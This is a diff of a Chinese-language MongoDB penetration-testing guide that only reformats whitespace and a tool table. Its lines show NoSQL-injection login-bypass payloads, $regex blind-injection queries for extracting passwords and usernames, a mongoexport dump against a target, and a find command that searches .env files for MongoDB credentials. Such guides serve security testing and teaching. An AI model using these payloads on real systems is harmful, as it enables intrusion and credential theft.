@@ -8,7 +8,6 @@
 
 ### 利用条件
 
-
 - MongoDB 监听在 0.0.0.0（3.6 之前默认配置）
 - 未启用认证（`authorization: disabled` 或未配置）
 - 27017 端口可达（无防火墙拦截）
@@ -205,11 +204,13 @@ mongoexport --host TARGET --port 27017 -d database_name -c users --query='{"role
 #### URL 参数格式
 
 ```
+
 username[$ne]=&password[$ne]=
 username=admin&password[$ne]=
 username[$gt]=&password[$gt]=
 username=admin&password[$regex]=.*
 username[$in][0]=admin&username[$in][1]=root&password[$ne]=
+
 ```
 
 **关键判断**: 返回 200 并包含登录成功特征（如 token、redirect、session cookie）即为注入成功。
@@ -217,23 +218,29 @@ username[$in][0]=admin&username[$in][1]=root&password[$ne]=
 ### 3.2 数据提取（$regex 逐字符盲注）
 
 ```
+
 # 判断密码第一个字符
+
 {"username": "admin", "password": {"$regex": "^a"}}  → 测试 a-z, A-Z, 0-9
 {"username": "admin", "password": {"$regex": "^b"}}
 ...
 
 # 确定第一位后继续第二位
+
 {"username": "admin", "password": {"$regex": "^aA"}}
 {"username": "admin", "password": {"$regex": "^aB"}}
 ...
 
 # 确定密码长度
+
 {"username": "admin", "password": {"$regex": "^.{6}$"}}  → 测试不同长度
 
 # 提取用户名列表
+
 {"username": {"$regex": "^a"}, "password": {"$ne": ""}}
 {"username": {"$regex": "^b"}, "password": {"$ne": ""}}
 ...
+
 ```
 
 #### Python 自动化盲注脚本
@@ -626,7 +633,7 @@ find / -name ".env" -exec grep -l "MONGO" {} \; 2>/dev/null
 ## 工具清单
 
 | 工具 | 地址 | 用途 |
-| ------|------|------|
+| ------ | ------ | ------ |
 | mongosh | MongoDB 官方自带 | MongoDB Shell 客户端（5.0+） |
 | mongo | MongoDB 官方自带 | 旧版 MongoDB Shell（4.x 及更早） |
 | mongodump | MongoDB 官方自带 | 数据库 BSON 全量导出 |
